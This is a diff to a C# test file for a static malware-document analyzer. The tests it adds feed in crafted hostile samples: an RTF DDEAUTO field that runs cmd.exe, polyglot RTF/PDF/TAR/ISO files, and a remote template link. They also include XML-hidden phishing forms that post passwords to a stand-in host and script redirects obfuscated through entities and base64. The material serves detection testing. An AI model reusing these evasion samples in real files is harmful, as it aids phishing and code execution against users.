@@ -117,7 +117,149 @@ public sealed class StaticArtifactAnalyzerTests
         Assert.Equal(type, result.DetectedFileType);
         Assert.NotEqual(ThreatVerdict.Benign, result.Verdict);
         Assert.Contains(result.Attachments!, a => a.FileName == "run.js");
-        Assert.Contains(result.Findings, f => f.StartsWith("The file is a ZIP archive at the same time"));
+        Assert.Contains(result.Findings, f => f.StartsWith("The file is of the type 'ZIP Archive' at the same time"));
+    }
+
+    /// <summary>Word and a PDF reader find what is meant for them wherever the other thing is.</summary>
+    [Theory]
+    [InlineData("a.doc", "%PDF-1.7\n1 0 obj\n<< /Type /Catalog >>\nendobj\n", "PDF Document")]
+    [InlineData("a.pdf", "%PDF-1.7\n1 0 obj\n<< /Type /Catalog >>\nendobj\n", "PDF Document")]
+    [InlineData("a.doc", "TAR", "TAR Archive")]
+    [InlineData("a.doc", "ISO", "ISO Disk Image")]
+    public void DocumentThatIsAnotherFileAsWell_IsReadAsBoth(string name, string other, string type)
+    {
+        const string start = "{\\rtf1{\\*\\x ";
+        const string command = "}{\\field{\\*\\fldinst DDEAUTO cmd.exe \"/c calc\"}}}";
+        byte[] file;
+        if (other == "TAR")
+        {
+            file = [.. Tar(start, Encoding.Latin1.GetBytes($" {command}".PadRight(1024)))[1024..]];
+            file = file.AsSpan().IndexOf(Encoding.Latin1.GetBytes(start)) == 0 ? file : throw new InvalidOperationException("The entry begins elsewhere.");
+        }
+        else if (other == "ISO")
+        {
+            file = [.. Iso(("notes.txt", "hello"u8.ToArray())), .. Encoding.Latin1.GetBytes(command)];
+            Encoding.Latin1.GetBytes(start).CopyTo(file, 0);
+        }
+        else
+        {
+            file = Encoding.Latin1.GetBytes($"{start}{other}{command}");
+        }
+
+        var result = Analyze(name, file);
+
+        Assert.Contains(result.MatchedRules, r => r.RuleId == "NL-YARA-020");
+        Assert.Contains(result.Findings, f => f.Contains("at the same time") && f.Contains($"'{type}'") && f.Contains("Rich Text"));
+    }
+
+    /// <summary>Four bytes that metafiles have, too, do not make a picture out of a document or an unknown file.</summary>
+    [Fact]
+    public void MarkOfAMetafile_CountsOnlyInAMetafile()
+    {
+        static byte[] Marked(byte[] file)
+        {
+            " EMF"u8.CopyTo(file.AsSpan(40));
+            return file;
+        }
+
+        var link = $@"{{\rtf1{{\*\generator {new string('R', 60)};}}{{\*\template https://template-host.sbs/a.dotm}}}}";
+        Assert.Contains(Analyze("a.doc", Marked(Encoding.ASCII.GetBytes(link))).MatchedRules, r => r.RuleId == "NL-YARA-016");
+        Assert.Equal(ThreatVerdict.Unknown, Analyze("a.7z", Marked([0x37, 0x7A, 0xBC, 0xAF, 0x27, 0x1C, .. Noise(500)])).Verdict);
+        Assert.Equal("Image", Analyze("a.emf", Marked([1, 0, 0, 0, .. Noise(500)])).DetectedFileType);
+    }
+
+    /// <summary>What is stored as it is at the beginning of an archive is a file in it, and not what the archive is.</summary>
+    [Fact]
+    public void PdfAtTheBeginningOfAnArchive_IsAFileInIt()
+    {
+        var pdf = "%PDF-1.7\n1 0 obj\n<< /Type /Catalog >>\nendobj\n"u8.ToArray();
+        var stored = Zip(("a.pdf", pdf), ("run.js", "x=1"u8.ToArray()));
+        Assert.All([("a.tar", Tar("a.pdf", pdf), "TAR Archive"), ("a.zip", stored, "ZIP Archive")], ((string Name, byte[] Content, string Type) file) =>
+        {
+            var result = Analyze(file.Name, file.Content);
+            Assert.Equal(file.Type, result.DetectedFileType);
+            Assert.Contains(result.Attachments!, a => a.DetectedFileType == "PDF Document");
+            Assert.DoesNotContain(result.Findings, f => f.Contains("at the same time"));
+        });
+    }
+
+    /// <summary>
+    /// A browser runs pages in any XML file, with any prefix and with abbreviations that the file defines, and Windows
+    /// runs a script whatever it mentions.
+    /// </summary>
+    [Theory]
+    [InlineData("a.xml", "<!-- schemas.microsoft.com/office/word/2003/wordml --><html xmlns='http://www.w3.org/1999/xhtml'><form action='https://collect.sign-in.cfd/p'><input type='password'/></form></html>")]
+    [InlineData("a.xml", "<?mso-application progid='Word.Document'?><html xmlns='http://www.w3.org/1999/xhtml'><form action='https://collect.sign-in.cfd/p'><input type='password'/></form></html>")]
+    [InlineData("a.xml", "<x:html xmlns:x='http://www.w3.org/1999/xhtml'><x:form action='https://collect.sign-in.cfd/p'><x:input type='password'/></x:form></x:html>")]
+    [InlineData("a.xml", "<a xmlns:x='http://www.w3.org/1999/&#120;html'><x:form action='https://collect.sign-in.cfd/p'><x:input type='password'/></x:form></a>")]
+    [InlineData("a.xml", "<!DOCTYPE a [<!ENTITY n 'http://www.w3.org/1999/xhtml'><!ENTITY f \"&#60;x:input type='password'/>\">]><a xmlns:x='&n;'><x:form action='https://collect.sign-in.cfd/p'>&f;</x:form></a>")]
+    [InlineData("a.xml", "<w:wordDocument xmlns:w='http://schemas.microsoft.com/office/word/2003/wordml'><x:form xmlns:x='http://www.w3.org/1999/xhtml' action='https://collect.sign-in.cfd/p'><x:input type='password'/></x:form></w:wordDocument>")]
+    public void PageInXml_IsReadAsAPage(string name, string content)
+    {
+        var result = Analyze(name, Encoding.ASCII.GetBytes($"<?xml version='1.0'?>{content}"));
+
+        Assert.Equal(ThreatVerdict.Suspicious, result.Verdict);
+        Assert.Contains(result.Findings, f => f.Contains("collect.sign-in.cfd"));
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://collect.sign-in.cfd/p");
+    }
+
+    [Theory]
+    [InlineData("a.wsf", "<job><script language='JScript'>/* schemas.microsoft.com/office/word/2003/wordml */ var u = 'aHR0cHM6Ly9maWxlcy5zaWduLWluLmNmZC9ydW4ucGhwP2lkPTQ3MTE=';</script></job>")]
+    [InlineData("a.svg", "<!DOCTYPE svg [<!ENTITY a 'https://files.sign'><!ENTITY b '-in.cfd/run.php?id=4711'>]><svg xmlns='http://www.w3.org/2000/svg'><s:script xmlns:s='http://www.w3.org/2000/svg'>location='&a;&b;'</s:script></svg>")]
+    public void ScriptInXml_IsReadAsAScript(string name, string content)
+    {
+        var result = Analyze(name, Encoding.ASCII.GetBytes($"<?xml version='1.0'?>{content}"));
+
+        Assert.NotEqual(ThreatVerdict.Benign, result.Verdict);
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://files.sign-in.cfd/run.php?id=4711");
+    }
+
+    /// <summary>Program code and notes can mention the marks of Office files.</summary>
+    [Theory]
+    [InlineData("a.cs", "var ns = \"http://schemas.microsoft.com/office/word/2003/wordml\"; // the namespace", "Plain Text")]
+    [InlineData("a.js", "var ns = 'http://schemas.microsoft.com/office/word/2003/wordml';", "JavaScript File")]
+    [InlineData("a.txt", "Word keeps macros of a web page in editdata.mso, next to filelist.xml.", "Plain Text")]
+    [InlineData("a.txt", "The mail had the headers MIME-Version: 1.0 and Content-Type: multipart/related.", "Plain Text")]
+    public void TextAboutOfficeFiles_StaysWhatItIs(string name, string content, string type)
+    {
+        var result = Analyze(name, Encoding.ASCII.GetBytes(content));
+
+        Assert.Equal((type, ThreatVerdict.Benign), (result.DetectedFileType, result.Verdict));
+    }
+
+    /// <summary>A list in the document says what a part is, so a page can have the name of any other part.</summary>
+    [Theory]
+    [InlineData("word/chunk.xml", "<html><p>Please <a href='https://files.sign-in.cfd/a'>sign in</a><br></html>")]
+    [InlineData("word/chunk.vml", "<!DOCTYPE html><!-- x --><html><p>Please <a href='https://files.sign-in.cfd/a'>sign in</a><br></html>")]
+    [InlineData("word/chunk.bin", "\r\n{\\rtf1{\\field{\\*\\fldinst HYPERLINK \"https://files.sign-in.cfd/a\"}{\\fldrslt here}}}")]
+    [InlineData("word/chunk.png", "MIME-Version: 1.0\r\nContent-Type: multipart/related; boundary=b\r\n\r\n--b\r\nContent-Type: text/html\r\n\r\n<a href='https://files.sign-in.cfd/a'>x</a>\r\n--b--")]
+    [InlineData("word/chunk", "<html><p>Please <a href='https://files.sign-in.cfd/a'>sign in</a><br></html>")]
+    public void PageThatADocumentTakesIn_IsRead(string part, string content)
+    {
+        var result = Analyze("a.docx", Office((part, Encoding.ASCII.GetBytes(content))));
+
+        Assert.Contains(result.CarvedIocs, i => i.Value == "https://files.sign-in.cfd/a");
+        Assert.Equal(Path.GetFileName(part), Assert.Single(result.Attachments!).FileName);
+    }
+
+    [Fact]
+    public void ControlInADocument_LeavesAGap()
+    {
+        var control = "<ax:ocx ax:classid='{BDD1F04B-858B-11D1-B16A-00C0F0283628}' xmlns:ax='http://schemas.microsoft.com/office/2006/activeX'/>"u8.ToArray();
+
+        Assert.Contains(Analyze("a.docx", Office(("word/activeX/activeX1.xml", control), ("word/activeX/activeX1.bin", Noise(300)))).Findings, f => f.Contains("ActiveX") && AnalysisGap.IsIn(f));
+    }
+
+    /// <summary>A few kilobytes of markup must not cost seconds for each part of a document.</summary>
+    [Fact]
+    public void DamagedMarkup_IsReadQuickly()
+    {
+        var part = Encoding.ASCII.GetBytes("<!A" + new string(' ', 60_000));
+        var clock = Stopwatch.StartNew();
+
+        Analyze("a.docx", Office([.. Enumerable.Range(0, 300).Select(i => ($"word/p{i}.xml", part))]));
+
+        Assert.True(clock.Elapsed < TimeSpan.FromSeconds(5), $"took {clock.Elapsed}");
     }
 
     /// <summary>Programs disagree about which of several joined archives they show, so each of them counts.</summary>
@@ -237,7 +379,7 @@ public sealed class StaticArtifactAnalyzerTests
 
         var result = Analyze("winmail.dat", file);
 
-        Assert.Equal(["run.ps1", "unnamed-attachment"], result.Attachments!.Select(a => a.FileName));
+        Assert.Equal(["message.rtf", "run.ps1", "unnamed-attachment"], result.Attachments!.Select(a => a.FileName).Order(StringComparer.Ordinal));
         Assert.Equal(ThreatVerdict.Malicious, result.Verdict);
         Assert.Contains(result.CarvedIocs, i => i.Value == "https://body.sign-in.cfd/x");
         Assert.Contains(Analyze("winmail.dat", file[..^4]).Findings, AnalysisGap.IsIn);
